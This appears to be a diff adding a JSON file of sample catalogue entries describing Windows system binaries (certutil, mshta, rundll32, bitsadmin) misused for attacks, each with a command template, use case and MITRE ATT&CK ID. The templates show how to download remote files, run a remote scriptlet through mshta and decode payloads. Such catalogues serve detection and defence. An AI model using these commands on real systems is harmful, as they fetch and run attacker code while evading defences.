@@ -1,0 +1,72 @@
+[
+ {
+  "Name": "Certutil.exe",
+  "Description": "made-up sample entry",
+  "Commands": [
+   {
+    "Command": "certutil.exe -urlcache -f {REMOTEURL:.exe} {PATH:.exe}",
+    "Description": "sample",
+    "Usecase": "Download a file",
+    "Category": "Download",
+    "Privileges": "User",
+    "MitreID": "T1105"
+   },
+   {
+    "Command": "certutil -decode {PATH:.b64} {PATH}",
+    "Description": "sample",
+    "Usecase": "Decode a file",
+    "Category": "Decode",
+    "Privileges": "User",
+    "MitreID": "T1140"
+   }
+  ],
+  "Full_Path": [
+   {
+    "Path": "C:\\Windows\\System32\\certutil.exe"
+   }
+  ]
+ },
+ {
+  "Name": "Mshta.exe",
+  "Commands": [
+   {
+    "Command": "mshta.exe javascript:a=GetObject(\"script:{REMOTEURL:.sct}\").Exec();close();",
+    "Usecase": "Run remote script",
+    "Category": "Execute",
+    "MitreID": "T1218.005"
+   }
+  ],
+  "Full_Path": [
+   {
+    "Path": "C:\\Windows\\System32\\mshta.exe"
+   }
+  ]
+ },
+ {
+  "Name": "Rundll32.exe",
+  "Commands": [
+   {
+    "Command": "rundll32.exe {PATH},EntryPoint",
+    "Usecase": "Run a DLL",
+    "Category": "Execute",
+    "MitreID": "T1218.011"
+   }
+  ],
+  "Full_Path": [
+   {
+    "Path": "C:\\Windows\\System32\\rundll32.exe"
+   }
+  ]
+ },
+ {
+  "Name": "Bitsadmin.exe",
+  "Commands": [
+   {
+    "Command": "bitsadmin /create 1 & bitsadmin /addfile 1 {REMOTEURL} {PATH} & bitsadmin /resume 1 & bitsadmin /complete 1",
+    "Usecase": "Download a file",
+    "Category": "Download",
+    "MitreID": "T1105"
+   }
+  ]
+ }
+]
